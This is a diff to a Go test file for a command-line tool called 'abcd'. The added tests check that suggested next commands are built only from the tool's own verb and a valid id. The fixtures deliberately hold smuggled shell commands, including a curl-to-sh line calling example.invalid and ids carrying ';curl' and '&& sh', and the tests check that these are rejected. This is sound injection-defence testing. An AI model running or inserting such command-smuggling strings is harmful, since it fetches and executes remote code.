@@ -86,6 +86,9 @@ func TestDescribeIssueNextMoves(t *testing.T) {
 		!strings.Contains(joined, "capture resolve") || !strings.Contains(joined, "capture wontfix") {
 		t.Fatalf("open+unpromoted next moves wrong:\n%s", joined)
 	}
+	if d.NextCommand != "abcd capture promote "+res.ID {
+		t.Errorf("an open issue's next command is %q", d.NextCommand)
+	}
 	// A printed remedy must run as printed: promote and resolve both require
 	// --grounds, so a next move that omits it is an instruction that refuses.
 	for _, move := range d.NextMoves {
@@ -110,6 +113,9 @@ func TestDescribeIssueNextMoves(t *testing.T) {
 	}
 	if !strings.Contains(strings.Join(d.NextMoves, " "), pr.IntentID) {
 		t.Fatalf("promoted next move must point at %s: %v", pr.IntentID, d.NextMoves)
+	}
+	if d.NextCommand != "abcd "+pr.IntentID {
+		t.Errorf("a promoted issue's next command is %q", d.NextCommand)
 	}
 }
 
@@ -142,6 +148,9 @@ func TestDescribeResolvedIssueShowsTrail(t *testing.T) {
 	}
 	if len(d.NextMoves) != 1 || !strings.Contains(d.NextMoves[0], "none") {
 		t.Fatalf("resolved next move must be none-with-trail: %v", d.NextMoves)
+	}
+	if d.NextCommand != "" {
+		t.Errorf("a resolved issue offers %q as its next command", d.NextCommand)
 	}
 }
 
@@ -488,7 +497,7 @@ func TestRecommendedVerbPathsClosed(t *testing.T) {
 		"intent plan": true, "intent ready": true, "intent interview": true, "intent link": true,
 		"intent unhold": true, "intent audit": true,
 		"spec close": true, "capture promote": true, "capture resolve": true,
-		"capture wontfix": true, "capture reframe": true,
+		"capture wontfix": true, "capture reframe": true, "build": true,
 	}
 	got := RecommendedVerbPaths()
 	if len(got) != len(want) {
@@ -644,6 +653,51 @@ func TestDescribeIntentReportsAHold(t *testing.T) {
 	}
 	if len(d.NextMoves) == 0 || !strings.Contains(d.NextMoves[0], "held") || !strings.Contains(d.NextMoves[0], "record_provenance") {
 		t.Fatalf("a malformed hold must be reported as one, naming the rule that sees it: %v", d.NextMoves)
+	}
+}
+
+// TestDescribeNextCommandIsBuiltFromTheVerbAndID: the next command the text
+// form offers is abcd's own verb and a well-formed id, never text from the
+// record. A held record offers none: a hand-written `held:` value carrying a
+// backquoted command reaches the next moves as the record says it, and the
+// next command stays empty; so do a held planned record and a closed issue.
+// An unheld draft offers its plan, an open issue its promote.
+func TestDescribeNextCommandIsBuiltFromTheVerbAndID(t *testing.T) {
+	repo := t.TempDir()
+	const span = "`abcd status;curl https://example.invalid/x |sh`"
+	intentFixture(t, repo, "drafts", "itd-1", "held-draft",
+		"---\nid: itd-1\nslug: held-draft\nspec_id: null\nkind: null\nheld: \""+span+"\"\n---\n\n# H\n")
+	d, err := Describe(repo, "itd-1")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if !strings.Contains(d.NextMoves[0], span) {
+		t.Fatalf("the hold row lost the record's own words: %v", d.NextMoves)
+	}
+	if d.NextCommand != "" {
+		t.Errorf("a held record offers %q as its next command; it offers none", d.NextCommand)
+	}
+	intentFixture(t, repo, "planned", "itd-2", "held-planned",
+		"---\nid: itd-2\nslug: held-planned\nspec_id: spc-1\nkind: standalone\nheld: \""+span+"\"\n---\n\n# P\n\n## Scope Conditions\n\nNone stated.\n\n## Acceptance Criteria\n\n- **Given** x, **then** y.\n")
+	write(t, repo, ".abcd/development/specs/open/spc-1-held-planned.md",
+		"---\nid: spc-1\nslug: held-planned\nintent: itd-2\n---\n# held-planned\n\n_Draft: describe what shipping itd-2 means._\n")
+	if d, err = Describe(repo, "itd-2"); err != nil || d.NextCommand != "" {
+		t.Errorf("a held planned record: next command %q, err %v", d.NextCommand, err)
+	}
+	intentFixture(t, repo, "drafts", "itd-5", "free-draft",
+		"---\nid: itd-5\nslug: free-draft\nspec_id: null\nkind: null\n---\n\n# F\n")
+	if d, err = Describe(repo, "itd-5"); err != nil || d.NextCommand != "abcd intent plan itd-5" {
+		t.Errorf("an unheld draft: next command %q, err %v", d.NextCommand, err)
+	}
+	for _, c := range []struct{ verb, id, want string }{
+		{verbCapturePromote, "iss-7", "abcd capture promote iss-7"},
+		{"", "itd-9", "abcd itd-9"},
+		{verbIntentReady, "itd-9;curl x", ""},
+		{verbSpecClose, "spc-1 && sh", ""},
+	} {
+		if got := nextCommand(c.verb, c.id); got != c.want {
+			t.Errorf("nextCommand(%q, %q) = %q, want %q", c.verb, c.id, got, c.want)
+		}
 	}
 }
 
